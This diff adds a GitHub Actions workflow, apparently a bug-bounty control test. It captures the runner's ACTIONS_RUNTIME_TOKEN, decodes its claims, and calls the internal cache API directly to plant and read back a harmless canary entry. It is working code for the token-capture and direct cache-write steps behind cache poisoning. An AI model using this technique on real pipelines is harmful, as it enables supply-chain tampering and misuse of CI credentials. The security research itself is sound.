@@ -1,0 +1,88 @@
+name: bbtest-poisonctl-504ba5c7
+on:
+  push:
+    branches: [main]
+    paths: ['.github/workflows/bbtest-poisonctl-504ba5c7.yml']
+permissions:
+  contents: read
+jobs:
+  rwctl:
+    runs-on: ubuntu-latest
+    steps:
+      - name: prepare local node action
+        run: |
+          mkdir -p localact
+          cat > localact/action.yml <<'ACTEOF'
+          name: tokdump
+          description: write runtime token to file
+          runs:
+            using: node24
+            main: index.js
+          ACTEOF
+          cat > localact/index.js <<'IDXEOF'
+          const fs = require('fs');
+          const t = process.env.ACTIONS_RUNTIME_TOKEN || '';
+          fs.writeFileSync('rt_token.txt', t);
+          console.log('TOKEN_LEN ' + t.length);
+          console.log('RESULTS_URL ' + (process.env.ACTIONS_RESULTS_URL || ''));
+          console.log('REFS ' + (process.env.GITHUB_REF || '') + ' REPO ' + (process.env.GITHUB_REPOSITORY || ''));
+          IDXEOF
+      - name: run node action to capture runtime token
+        uses: ./localact
+      - name: seed own-repo canary and read it back
+        run: |
+          python3 - <<'PY'
+          import json, os, hashlib, base64, urllib.request, urllib.error
+
+          tok = open('rt_token.txt').read().strip()
+          print('TOKEN_LEN_PY', len(tok))
+          p = tok.split('.')[1] if tok.count('.') == 2 else ''
+          claims = json.loads(base64.urlsafe_b64decode(p + '=' * (-len(p) % 4))) if p else {}
+          print('CLAIMS repository_id', claims.get('repository_id'), 'run_id', claims.get('run_id'),
+                'job_id', claims.get('job_id'), 'ac', claims.get('ac'), 'exp', claims.get('exp'))
+          print('TOKEN_SHA256', hashlib.sha256(tok.encode()).hexdigest())
+
+          BASE = 'https://actions-results-receiver-production.githubapp.com'
+          KEY = 'bbtest-rwctl-504ba5c7'
+          CTL = 'bbtest-rwctl-504ba5c7-nom'
+          VERSION = '997ccf8f3a77bd5c8ec2670f434150082242c19d5c164f45496d236428bb6756'
+          PAYLOAD = b'bbtest-rwctl-payload-504ba5c7-a04046db'
+          print('CANARY_SHA256', hashlib.sha256(PAYLOAD).hexdigest(), 'LEN', len(PAYLOAD))
+
+          def twirp(method, body):
+              req = urllib.request.Request(BASE + '/twirp/github.actions.results.api.v1.CacheService/' + method,
+                                           data=json.dumps(body).encode(), method='POST',
+                                           headers={'Authorization': 'Bearer ' + tok, 'Content-Type': 'application/json'})
+              try:
+                  with urllib.request.urlopen(req, timeout=90) as r:
+                      t = r.read().decode(errors='replace'); print('TWIRP', method, r.status, t); return r.status, t
+              except urllib.error.HTTPError as e:
+                  t = e.read().decode(errors='replace'); print('TWIRP', method, e.code, t); return e.code, t
+
+          def seed(key):
+              st, txt = twirp('CreateCacheEntry', {'key': key, 'version': VERSION})
+              if st != 200:
+                  return
+              j = json.loads(txt)
+              url = j.get('signed_upload_url') or j.get('signedUploadUrl') or ''
+              print('UPLOAD_URL_LEN', len(url))
+              if url:
+                  put = urllib.request.Request(url, data=PAYLOAD, method='PUT',
+                                               headers={'x-ms-blob-type': 'BlockBlob', 'x-ms-version': '2020-10-02', 'Content-Type': 'application/octet-stream'})
+                  try:
+                      with urllib.request.urlopen(put, timeout=120) as r:
+                          print('UPLOAD', r.status)
+                  except urllib.error.HTTPError as e:
+                      print('UPLOAD_ERR', e.code, e.read().decode(errors='replace')[:300])
+              st2, txt2 = twirp('FinalizeCacheEntryUpload', {'key': key, 'version': VERSION, 'size_bytes': str(len(PAYLOAD))})
+              print('FINALIZE_STATUS', st2)
+
+          seed(KEY)
+          st, txt = twirp('GetCacheEntryDownloadURL', {'key': KEY, 'restore_keys': [], 'version': VERSION})
+          if st == 200:
+              j = json.loads(txt); print('OWN_READ ok', j.get('ok'), 'matched_key', j.get('matched_key'))
+              dl = j.get('signed_download_url') or ''
+              if dl:
+                  with urllib.request.urlopen(urllib.request.Request(dl), timeout=120) as r:
+                      b = r.read(); print('DOWNLOAD', r.status, len(b), hashlib.sha256(b).hexdigest(), b[:200])
+          PY
